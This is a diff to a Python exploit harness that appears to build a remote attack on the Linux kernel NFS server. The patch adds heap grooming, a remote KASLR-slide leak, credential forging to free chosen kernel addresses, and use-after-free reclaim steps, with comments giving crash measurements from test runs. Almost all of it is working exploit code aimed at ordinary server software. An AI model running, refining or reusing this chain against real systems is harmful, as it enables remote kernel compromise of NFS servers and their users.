@@ -109,6 +109,7 @@ MODE = sys.argv[3] if len(sys.argv) > 3 else os.environ.get("TF_MODE",
 KC_ON = os.environ.get("TF_KC", "0") in ("1", "yes", "true")
 # the session scan (KC.sess) costs ~15 s: off for the long runs
 KC_SESS = os.environ.get("TF_KC_SESS", "1") in ("1", "yes", "true")
+RPC_TIMEOUT = float(os.environ.get("TF_RPC_TIMEOUT", "120"))
 MARCH_ON = os.environ.get("TF_MARCH", "0") in ("1", "yes", "true") or \
     MODE == "march"
 NO_TRIGGER = os.environ.get("TF_NO_TRIGGER", "0") in ("1", "yes", "true")
@@ -379,6 +380,9 @@ def wire_map(ch, sid, nslots=SLOTS, tries=4):
             st_d, _q, _t = store_sweep(ch, sid, src, Z.build_disarm(),
                                        "map_disarm", 1)
             rec("map_disarm", src=src, dst=dst, status=st_d)
+            if st_d in Z.STORE_OK:
+                ch.armed_log = [x for x in ch.armed_log
+                                if not (x["sid"] == sid and x["w"] == src)]
         except (Z.Abort, C2.Refuse) as exc:
             rec("map_disarm", src=src, dst=dst, why=str(exc)[:120])
         off, nrec = geometry_off(blob)
@@ -521,6 +525,54 @@ def store_sweep(ch, sid, idx, tag, label, cachethis, sock=None):
     return (tried[-1][1] if tried else None), None, tried
 
 
+def conn_control(ch):
+    """Create the conn chunk's session on a DEDICATED clientid, then drain the
+    callback probe that the CREATE_SESSION queues.
+
+    nfsd4_create_session() ends with nfsd4_probe_callback(clp)
+    (nfs4state.c:3744): the callback worker's nfsd4_process_cb_update() walks
+    clp->cl_sessions -> se_conns (nfsd4callback.c:1355).  On the shared harness
+    client that walk visits the carrier session whose conn we recycle into the
+    payload, i.e. it follows cn_persession.next == a payload word -> oops and
+    a held cl_lock -> laundromat soft lockup (measured i26, Workqueue:
+    nfsd4_callbacks, RBX=0x0000000200000000).  A fresh client owns only S2, so
+    a late probe cannot reach any other session.  This MUST run before P is
+    freed: EXCHANGE_ID/CREATE_SESSION allocate kmalloc-64 objects (client
+    creds, the creating transport's conn) that would otherwise take P."""
+    ch.cn.cid = None
+    ch.cn.csseq = 0
+    ch.cn.exchange_id()
+    sid, _c, _r = ch.cn.create_session(Z.MAXRESP_CACHED, 1, "conn_control")
+    drain = float(os.environ.get("TF_PROBE_DRAIN", "4.0"))
+    time.sleep(drain)                  # the probe walks an S2 with no X conn
+    stage("conn_control", True, sid=sid.hex(), drain=drain)
+    return sid
+
+
+def xid_impl(sock, domain, nii_name=b"tf2impl", label="impl_id"):
+    """EXCHANGE_ID carrying a 64-byte IMPLEMENTATION DOMAIN.
+
+    The T chunk cannot be a client name's kmemdup: reclaiming the march
+    name's chunk makes a new cl_name collide with the march client whose
+    cl_name.data aliases the same address, so nfsd4_exchange_id() finds it,
+    expires it and kfree()s the chunk (measured i28).  A group_info cannot
+    carry it either (svcauth_unix_accept() calls groups_sort(), awaiting
+    u32 order).  `nii_domain` is copied verbatim by xdr_netobj_dup() into
+    cl_nii_domain, is NOT in any name tree, and lives as long as the client.
+    The owner name stays short so compare_blob() cannot match the 64-byte
+    march name."""
+    body = (Z.p32(Z.OP_EXCHANGE_ID)
+            + Z.p64(int.from_bytes(os.urandom(8), "big"))
+            + Z.opaque(b"ti" + os.urandom(6))
+            + Z.p32(0) + Z.p32(0)                 # flags, spa_how = SP4_NONE
+            + Z.p32(1)                            # one implementer id
+            + Z.opaque(domain) + Z.opaque(nii_name)
+            + Z.p64(0) + Z.p32(0))                # nfstime4
+    st, rb, _f = sock.call(Z.compound(b"", [body]), label=label)
+    st2, ops = Z.walk(rb)
+    return st2, (ops[0][1] if ops else None)
+
+
 def free_slot(ch, sid, idx, label="free"):
     """cachethis=0 SEQUENCE: nfsd4_store_cache_entry -> free_svc_cred ->
     put_group_info/kfree(cr_principal) of THAT slot's cred."""
@@ -544,8 +596,59 @@ def kfree_via_forge(ch, sid, w, t, addr, label="kfree"):
 
 
 # -------------------------------------------------------------------- victim
+def remote_slide(ch, maxv):
+    """TF-A's remote KASLR slide, ported to this harness.
+
+    The end-game victim is primed with 14-gid AUTH_UNIX creds (the triplet),
+    and its page+1 carries no text pointers (measured i31/i32: 0 words).  TF-A
+    measured the lever separately: FILL + WARM unprimed 42-slot sessions, then
+    a 42-slot session with a conn spray RIGHT AFTER CREATE_SESSION, prime_null
+    (AUTH_NULL -> no group_info), then the OOB window votes r3x3.  The slide is
+    global, so it is acquired here on dedicated victims and the end-game chain
+    reuses it.  Nothing in this function touches kcore."""
+    warm = int(os.environ.get("TF_WARM", "48"))
+    nconn = int(os.environ.get("TF_NCONN", "48"))
+    t0 = time.time()
+    for k in range(warm):
+        ch.cn.create_session(ch.p.maxresp_cached, SLOTS, "warm%02d" % k)
+    rec("slide_warm", sessions=warm, seconds=round(time.time() - t0, 2))
+    for k in range(maxv):
+        try:
+            base_socks = len(ch.socks)
+            sid, cached, reqs = ch.new_slot_session(ch.p.maxresp_cached, SLOTS,
+                                                   "slide%02d" % k)
+            made = ch.bind_conns(sid, nconn)
+            ch.prime_null(sid, SLOTS)
+            succ = {i: None for i in range(SLOTS)}
+            ch.succm[sid] = succ
+            ch.pairs[sid] = []
+            found = ch.discover(sid, SLOTS, succ)
+            off, _blob, info = wire_map(ch, sid, SLOTS)
+            if off is None:
+                rec("slide_victim", k=k, sid=sid.hex(), conns=made,
+                    pairs=found, why="no wire map: %s" % info)
+            else:
+                ch.map_offsets(sid, off)
+                sl, sv = vote_windows(ch, sid, off)
+                rec("slide_victim", k=k, sid=sid.hex(), conns=made,
+                    pairs=found, mapped=len(off), slide=None if sl is None
+                    else hx(sl), info=sv)
+                if sl is not None:
+                    log("[S] remote slide %#x from victim %d (%d conns)"
+                        % (sl, k, made))
+                    return sl, sv
+        except (Z.Abort, C2.Refuse, C2.ListBug, OSError) as exc:
+            rec("slide_victim", k=k, why=str(exc)[:200])
+        finally:
+            try:
+                ch.drop_groom(base_socks)
+            except Exception:                                    # noqa: BLE001
+                pass
+    return None, {}
+
+
 def build_victim(ch, args, index=0):
-    if index == 0:
+    if index == 0 and not getattr(ch, "_tf2_filled", False):
         ch.fill96(why="before the TF-2b victim")
     found = ch.p1_victim(index)
     sid = ch.vsid
@@ -788,7 +891,7 @@ def vehicle_plan(veh):
     d_off = off[anchor] - Z.SLOT_STRIDE
     Z.need(off[anchor_src] == d_off, "%s: anchor writer offset mismatch", veh["tag"])
     pool = [(s, t) for (s, t) in pairs
-            if t != anchor and s != anchor_src
+            if t not in (anchor, anchor_src) and s not in (anchor_src, anchor)
             and off[t] >= d_off + Z.VICTIM_MIN_MARGIN]
     Z.need(len(pool) >= 3, "%s: only %d usable victim(s)", veh["tag"], len(pool))
     pool.sort(key=lambda p: p[1])                      # ascending SLOT INDEX
@@ -808,6 +911,12 @@ def vehicle_forge(ch, veh, vp, principals):
     sid = veh["sid"]
     plan = vp["plan"]
     Z.need(len(principals) == len(plan), "principal count")
+    anchor, asrc = vp["anchor"], vp["anchor_src"]
+    for p in plan:
+        # never forge the reserved anchor pair (see vehicle_plan_n)
+        Z.need(p["dst"] not in (anchor, asrc) and p["src"] not in (anchor, asrc),
+               "%s: forge slot %s uses the reserved anchor pair (%s,%s)",
+               veh["tag"], p["dst"], anchor, asrc)
     for p, addr in zip(plan, principals):
         st = ch.store(sid, p["src"], C2.build_forge(addr), "forge",
                       succ_idx=p["dst"])
@@ -861,6 +970,10 @@ def disarm_vehicle_strict(ch, veh):
             if a["sid"] == sid and a.get("t") not in forged_dst]
     for a in todo:
         w, t = a["w"], a.get("t")
+        if w in forged_dst:
+            rec("disarm2_fail", w=w, t=t, why="armed writer is itself forged")
+            left += 1
+            continue
         try:
             st, q, tried = store_sweep(ch, sid, w, Z.build_disarm(), "disarm2", 1)
         except (Z.Abort, C2.Refuse) as exc:
@@ -1134,6 +1247,19 @@ class TF2Chain(Z5.SafeChain):
         Z.need(cached == self.p.maxresp_cached and reqs >= n,
                "granted cached=%d maxreqs=%d (need %d/%d)", cached, reqs,
                self.p.maxresp_cached, n)
+        # TF-A's slide lever: conns allocated RIGHT AFTER CREATE_SESSION.  They
+        # put tcp_prot/text pointers in the kmalloc-64 page that becomes
+        # page+1 of the slot page, i.e. the part the OOB window leaks.  Without
+        # it page+1 is empty and the remote slide vote sees 0 text words
+        # (measured i31: 24 windows, words=0).
+        nconn = (int(os.environ.get("TF_NCONN", "64"))
+                 if os.environ.get("TF_SPRAY", "1") != "0" else 0)
+        if nconn:
+            made = self.bind_conns(sid, nconn)
+            rec("spray", sid=sid.hex(), n=nconn, made=made,
+                socks=len(self.socks))
+            log("[S] conn spray: %d/%d conn(s) bound after CREATE_SESSION"
+                % (made, nconn))
         ok = self.prime_victim(sid, min(n, self.p.prime_count), self.ident)
         Z.need(ok >= min(n, self.p.prime_count) - 2, "only %d/%d slots primed",
                ok, min(n, self.p.prime_count))
@@ -1241,8 +1367,18 @@ def vehicle_plan_n(veh, n):
     d_off = off[anchor] - Z.SLOT_STRIDE
     Z.need(off[anchor_src] == d_off, "%s: anchor writer offset mismatch",
            veh["tag"])
+    # The anchor pair is RESERVED: vehicle_verify() arms it AFTER the forge,
+    # so neither of its two slots may carry a forged cred.
+    #   * dst == anchor_src: the verify would run a SEQUENCE on a slot whose
+    #     cr_principal is the target -> nfsd4_sequence_done -> kfree(target)
+    #     (measured i22: __slab_free+0x21b, then a 120 s RPC timeout);
+    #   * dst == anchor: the forged anchor's own cred would be used by the
+    #     replay branch (and could not be disarmed: "armed writer is itself
+    #     forged", measured i23).
+    #   * src == anchor/anchor_src: the forge store would run through the
+    #     armed anchor pair (C7: put_group_info on GROUP_INFO -> oops).
     pool = [(s, t) for (s, t) in pairs
-            if t != anchor and s != anchor_src
+            if t not in (anchor, anchor_src) and s not in (anchor_src, anchor)
             and off[t] >= d_off + Z.VICTIM_MIN_MARGIN]
     Z.need(len(pool) >= n, "%s: only %d usable victim(s) for n=%d",
            veh["tag"], len(pool), n)
@@ -1292,7 +1428,20 @@ def build_vehicle_verified(ch, tag, principals):
             rec("vehicle_reject", tag=tag, k=k, why=str(exc)[:300])
             continue
         vp = vehicle_plan_n(veh, len(principals))
-        if KCX.on:
+        # Every arm left behind by wire_map (a failed replay leaves one) must
+        # be cleared BEFORE the forge: once a slot carries a forged cred it can
+        # no longer serve as the writer of its own disarm ("armed writer is
+        # itself forged", measured i23) and a store on it runs
+        # free_svc_cred(kfree(forged principal)) (measured i22,
+        # __slab_free+0x21b).  A failed pre-disarm poisons the session: leak it.
+        try:
+            disarm_vehicle_strict(ch, veh)
+        except (Z.Abort, C2.Refuse) as exc:
+            last = exc
+            rec("vehicle_reject", tag=tag, k=k,
+                why="pre-disarm: %s" % str(exc)[:200])
+            continue
+        if KCX.on and KC_SESS:
             # PRE-CONTROL (probe_vpage style): the vehicle page must be 100 %
             # ours before anything is forged into it (inuse == 42, all 42
             # slots on the 0x60 grid of one page, every cred free-path safe).
@@ -1311,7 +1460,7 @@ def build_vehicle_verified(ch, tag, principals):
         # successor keeps cr_group_info = GROUP_INFO and put_group_info() at
         # DESTROY writes into cpu_entry_area.
         disarm_vehicle_strict(ch, veh)
-        if KCX.on:
+        if KCX.on and KC_SESS:
             kc_vehicle_audit(ch, veh, principals[0] if principals else None)
         stage("vehicle_%s" % tag, True, k=k, seconds=round(time.time() - t0, 2),
               sid=veh["sid"].hex(), principals=[hx(a) for a in principals],
@@ -1335,15 +1484,27 @@ def destroy_vehicle(ch, veh, expect=(), label="destroy"):
     return out
 
 
-def conn_by_sequence(ch, X, label="conn"):
+def conn_by_sequence(ch, X, label="conn", sid=None):
     """(b) SEQUENCE(AUTH_NULL) on the fresh socket X.  AUTH_NULL == no request
-    group_info, so alloc_conn() (nfsd4_sequence, nfs4state.c:3982) is the first
-    kmalloc-64 of the request and takes the freelist head."""
-    ch.cn.seq += 1
-    st = X.call(Z.compound(b"", [Z.op_sequence(ch.carrier, ch.cn.seq, 0, 0)]),
+    group_info, so alloc_conn() (nfsd4_sequence, nfsd4state.c:3982) is the first
+    kmalloc-64 of the request and takes the freelist head.
+
+    `sid` should be a session of a DEDICATED client (see conn_client): every
+    CREATE_SESSION queues nfsd4_probe_callback() for the client it belongs to,
+    and that worker walks cl->cl_sessions -> se_conns (nfsd4callback.c:1355).
+    On the shared harness clientid that walk reaches this conn after it has
+    been recycled into the payload (cn_persession.next = payload word) and
+    oopses (measured i26)."""
+    # A slot seqid is per-session: the carrier's counter (ch.cn.seq) means
+    # 10063 on the fresh control session, whose slot 0 is at sl_seqid 0.
+    tgt = sid or ch.carrier
+    seqid = 1 if sid is not None else (ch.cn.seq + 1)
+    if sid is None:
+        ch.cn.seq = seqid
+    st = X.call(Z.compound(b"", [Z.op_sequence(tgt, seqid, 0, 0)]),
                 cred=None, label=label)[0]
-    rec("conn_seq", label=label, status=st, carrier=ch.carrier.hex(),
-        seqid=ch.cn.seq, auth="null")
+    rec("conn_seq", label=label, status=st, carrier=tgt.hex(),
+        seqid=seqid, auth="null")
     Z.need(st == Z.E_OK, "SEQUENCE(AUTH_NULL) on X -> %s", Z.status_name(st))
     return st
 
@@ -1398,6 +1559,18 @@ def run_endgame(ch, args):
     ch.p0()
     maxv = int(os.environ.get("TF_VICTIMS", "15"))
     slide, sv = None, {}
+    if need_slide:
+        # TF-A's groom on dedicated victims (the end-game victim cannot host
+        # it: its page+1 carries no text pointers).  See remote_slide().
+        if not getattr(ch, "_tf2_filled", False):
+            ch.fill96(why="before the remote slide phase")
+            ch._tf2_filled = True
+        slide, sv = remote_slide(ch, int(os.environ.get("TF_SLIDE_VICTIMS", "8")))
+        rec("slide_remote", slide=None if slide is None else hx(slide),
+            info=sv, truth=hx(_slide_truth()))
+        Z.need(slide is not None, "no remote slide after %s slide victim(s)",
+               os.environ.get("TF_SLIDE_VICTIMS", "8"))
+        need_slide = False
     if forced:
         # INSTRUMENT ONLY: exercise the end-game with the true slide and no
         # lottery.  A remote-only run never sets this.
@@ -1430,8 +1603,12 @@ def run_endgame(ch, args):
                 mism = [q for q in range(SLOTS)
                         if (kaddrs[q] - base) != offmap.get(q) or
                         (kaddrs[q] & ~0xFFF) != base]
+                pg = KCX.page(base) or {}
                 rec("kc_map_check", k=k, bad=mism, n=len(mism),
-                    wire_ok=not mism,
+                    wire_ok=not mism, page=hx(base), slot0=hx(kaddrs[0]),
+                    page_inuse=pg.get("inuse"), page_objects=pg.get("objects"),
+                    grid_ok=(sorted(a - base for a in kaddrs) ==
+                             [0x60 * i for i in range(SLOTS)]),
                     page_shared=len({a & ~0xFFF for a in kaddrs}) == 1)
         # correction #1, the provable form of `len(bad) == 0`: the wire map is
         # a complete bijection onto the 0x60 grid (a single foreign object
@@ -1461,7 +1638,7 @@ def run_endgame(ch, args):
                 ot = w = t = None
             if t is not None:
                 blob, w, t = gradient_blob(ch, sid, offmap, ot)
-                if KCX.on:
+                if KCX.on and KC_SESS:
                     sl = KCX.sess(sid)
                     if sl:
                         base = KCX.q(sl + 176) & ~0xFFF
@@ -1508,6 +1685,27 @@ def run_endgame(ch, args):
         cand = trip[0]
     P = cand["P"]
     jP = cand["idx"][0]
+    # The two-store arm used by every oracle FREES the arm writer's own cred
+    # (free_svc_cred -> put_group_info/kfree of w's group_info).  If w owns one
+    # of the three triplet chunks, that kfree kills it before the DESTROY
+    # (measured i20: kfree(P) -> kernel BUG at mm/slub.c:305 in
+    # nfsd4_put_session_locked, P already free).  So the arm writer must not be
+    # the owner of P, P+0x40 or P+0x80.
+    Z.need(w not in cand["idx"], "the arm writer %s owns a triplet chunk "
+           "(idx %s): rebuild the victim", w, cand["idx"])
+    # wire-only proof that each of the three chunks still holds OUR LIVE
+    # 14-gid group_info of that very slot (groups_equal on the real bytes):
+    # 11002 iff the memory at G is exactly ident.gids(slot).
+    trip_ok = []
+    for _k, _g in enumerate((P, P + 0x40, P + 0x80)):
+        _idx = cand["idx"][_k]
+        _gids = sorted(ch.ident.gids(_idx))
+        _m, _st = oracle(ch, sid, w, t, _g, 0x7777, 0x8888, _gids,
+                         "trip%d" % _k)
+        trip_ok.append(bool(_m))
+    stage("trip_verify_remote", all(trip_ok), match=trip_ok)
+    Z.need(all(trip_ok), "the triplet is not three live 14-gid group_infos of "
+           "this session: %s", trip_ok)
     rec("trip_target", P=hx(P), gis=[hx(P), hx(P + 0x40), hx(P + 0x80)],
         offs=[hx(o) for o in cand["offs"]], idx=cand["idx"],
         same_page=len({g & ~0xFFF for g in (P, P + 0x40, P + 0x80)}) == 1,
@@ -1529,15 +1727,18 @@ def run_endgame(ch, args):
     # ---- (d) the two vehicles, built AFTER the target, before any free ----
     # v1 frees A+0x80, A+0x40, A (head P) in ONE DESTROY; v2 frees the live
     # conn at P again (head P) so the three names can take P, P+0x40, P+0x80.
-    v1 = build_vehicle_verified(ch, "v1", [P + 0x80, P + 0x40, P])
-    v2 = build_vehicle_verified(ch, "v2", [P])
+    vA = build_vehicle_verified(ch, "vA", [P + 0x80])
+    vB = build_vehicle_verified(ch, "vB", [P + 0x40, P])
+    vC = build_vehicle_verified(ch, "vC", [P])
+    vD = build_vehicle_verified(ch, "vD", [P + 0x80])
 
     # ---- sockets pre-connected: a TCP setup allocates, keep it out of the
     # critical window ----
     stats = ch.stats
-    X = Z.Transport(HOST, PORT, stats, "X")
-    NM = [Z.Transport(HOST, PORT, stats, "nm%d" % i) for i in range(3)]
-    GX = Z.Transport(HOST, PORT, stats, "gate")
+    X = Z.Transport(HOST, PORT, stats, "X", timeout=RPC_TIMEOUT)
+    NM = [Z.Transport(HOST, PORT, stats, "nm%d" % i, timeout=RPC_TIMEOUT)
+          for i in range(3)]
+    GX = Z.Transport(HOST, PORT, stats, "gate", timeout=RPC_TIMEOUT)
     log("[T] sockets pre-connected: X + 3 names + gate")
 
     # ---- gate0: P must be allocated right now ----------------------------
@@ -1549,44 +1750,52 @@ def run_endgame(ch, args):
         return 2
     stage("gate0", True, why="P does not hold the gate pattern")
 
-    # ---- 1. free P (the triplet slot's own 14-gid group_info) ------------
-    stf, qf, tried = free_slot(ch, sid, jP, "freeP")
-    rec("freeP", status=stf, seqid=hx(qf), tried=tried)
-    Z.need(stf == Z.E_OK, "free of P failed (%s)" % Z.status_name(stf))
-    st = kc_chunk(P, "after_freeP")
-    stage("freeP", st is None or st["freed"], page=None if st is None
-          else st["page"])
+    # ---- the conn's session: a DEDICATED clientid (see conn_control) ------
+    # It MUST be created before P is freed: its EXCHANGE_ID/CREATE_SESSION
+    # allocate kmalloc-64 objects that would otherwise take P.
+    conn_sid = conn_control(ch)
+
+    # ---- 1. vA frees P+0x80 alone: the page-activity probe ---------------
+    # NO free_slot() anywhere: a store on a victim slot runs free_svc_cred()
+    # on a cred whose cr_principal can be reply-copy garbage (measured:
+    # __slab_free+0x21b, CR2 = a user address).  Every free below is a
+    # DESTROY of a session whose slots were forged by OUR tag (principal =
+    # the target, cr_group_info = 0), i.e. a clean kfree(target).
+    fr = destroy_vehicle(ch, vA, (P + 0x80,), "vA")
+    st = kc_chunk(P + 0x80, "after_vA")
+    stage("free_march_target", st is None or st["freed"],
+          freed=[[hx(a), f] for a, f in fr], kc=st)
 
     # ---- 2. MARCH (fatal on miss): the page-activity proof ---------------
     MG = [0x5D5D0004]
     hit_at = None
     for q in range(MARCH_BUDGET):
         xid(GX, owner_name(0x7C7D0000 + q, MG), label="march_name")
-        hit, _ = oracle(ch, sid, w, t, P, 0x7777, 0x8888, MG, "march%d" % q,
-                        quiet=True)
+        hit, _ = oracle(ch, sid, w, t, P + 0x80, 0x7777, 0x8888, MG,
+                        "march%d" % q, quiet=True)
         if hit:
             hit_at = q + 1
             break
-    rec("march", allocations=hit_at, budget=MARCH_BUDGET, P=hx(P),
+    rec("march", allocations=hit_at, budget=MARCH_BUDGET, G=hx(P + 0x80),
         page_off=hx(P & 0xFFF), strict=STRICT_MARCH,
         kc_page=(KCX.page(P) if KCX.on else None))
     if hit_at is None:
         stage("march", False, budget=MARCH_BUDGET)
         if STRICT_MARCH:
             log("[!] march missed in %d allocations: the page was never "
-                "reactivated, refusing to free anything" % MARCH_BUDGET)
+                "reactivated, refusing to go on" % MARCH_BUDGET)
             return 3
     else:
         stage("march", True, allocations=hit_at)
 
-    # ---- 3. free A+0x80, A+0x40, A with ONE DESTROY_SESSION -------------
-    fr = destroy_vehicle(ch, v1, (P + 0x80, P + 0x40, P), "v1")
+    # ---- 3. free P+0x40, P (descending) with ONE DESTROY -----------------
+    fr = destroy_vehicle(ch, vB, (P + 0x40, P), "vB")
     ok1 = all(f for _a, f in fr) if fr else None
-    stage("free3_by_destroy", ok1 is not False, freed=[
-        [hx(a), f] for a, f in fr])
+    stage("free_pair_by_destroy", ok1 is not False,
+          freed=[[hx(a), f] for a, f in fr])
 
-    # ---- 4. the conn: SEQUENCE(AUTH_NULL) on X, first kmalloc-64 --------
-    conn_by_sequence(ch, X, "conn")
+    # ---- 4. the conn: SEQUENCE on X, first kmalloc-64 = alloc_conn() -----
+    conn_by_sequence(ch, X, "conn", sid=conn_sid)
     time.sleep(0.02)
     cc = kc_conn(P, ch, "conn")
     stage("conn_at_P", cc is None or cc["P_is_conn"],
@@ -1596,19 +1805,31 @@ def run_endgame(ch, args):
         log("[!] P is not the conn: the conn was allocated elsewhere")
         return 4
 
-    # ---- 5. free the live conn at P again with ONE DESTROY_SESSION ------
-    fr2 = destroy_vehicle(ch, v2, (P,), "v2")
+    # ---- 5. name_S takes P+0x40 (freelist head after alloc_conn took P) --
+    def take(idx, nm, lab):
+        stx, ost = xid(NM[idx], nm, label="name_" + lab)
+        rec("reclaim", label=lab, rpc=stx, status=ost, name=nm.hex())
+        Z.need(ost in (0, None), "EXCHANGE_ID %s -> %s", lab, ost)
+
+    take(1, name_S, "S")
+
+    # ---- 6. free the live conn at P (ONE DESTROY, no alloc_conn) --------
+    fr2 = destroy_vehicle(ch, vC, (P,), "vC")
     ok2 = all(f for _a, f in fr2) if fr2 else None
     stage("freeP_by_destroy", ok2 is not False, freed=[[hx(a), f] for a, f in fr2])
     if ok2 is False:
         return 5
-
-    # ---- 6. three owner names, LIFO: A(P), S(P+0x40), T(P+0x80) ---------
-    for q, (nm, lab) in enumerate(((name_A, "A"), (name_S, "S"),
-                                  (name_T, "T"))):
-        stx, ost = xid(NM[q], nm, label="name_" + lab)
-        rec("reclaim", label=lab, rpc=stx, status=ost, name=nm.hex())
-        Z.need(ost in (0, None), "EXCHANGE_ID %s -> %s", lab, ost)
+    # ---- 7. name_A takes P (LIFO head), then free + reclaim P+0x80 ------
+    take(0, name_A, "A")
+    fr3 = destroy_vehicle(ch, vD, (P + 0x80,), "vD")
+    ok3 = all(f for _a, f in fr3) if fr3 else None
+    stage("free_T_by_destroy", ok3 is not False,
+          freed=[[hx(a), f] for a, f in fr3])
+    # T: a 64-byte IMPLEMENTER DOMAIN on a fresh client (NOT a cl_name; see
+    # xid_impl).  cl_nii_domain is kmemdup'd at the freelist head (P+0x80).
+    stx, ost = xid_impl(NM[2], name_T, label="tchunk")
+    rec("tchunk", rpc=stx, status=ost, exact=name_T.hex())
+    Z.need(ost in (0, None), "EXCHANGE_ID(impl_id) -> %s", ost)
     if KCX.on:
         for g, nm, lab in ((P, name_A, "A"), (P + 0x40, name_S, "S"),
                            (P + 0x80, name_T, "T")):
@@ -1750,6 +1971,12 @@ def main():
         page_offset_base=hx(PAGE_OFF), vmemmap_base=hx(VMEMMAP),
         text=hx(SYMS.get("_text")), slide_truth=hx(_slide_truth()))
     install_mark_cred(ch)
+    for _sock in (getattr(ch.cn, "t", None),):
+        if _sock is not None:
+            try:
+                _sock.s.settimeout(RPC_TIMEOUT)
+            except OSError:
+                pass
     rc = 9
     try:
         if MODE in ("march", "probe"):
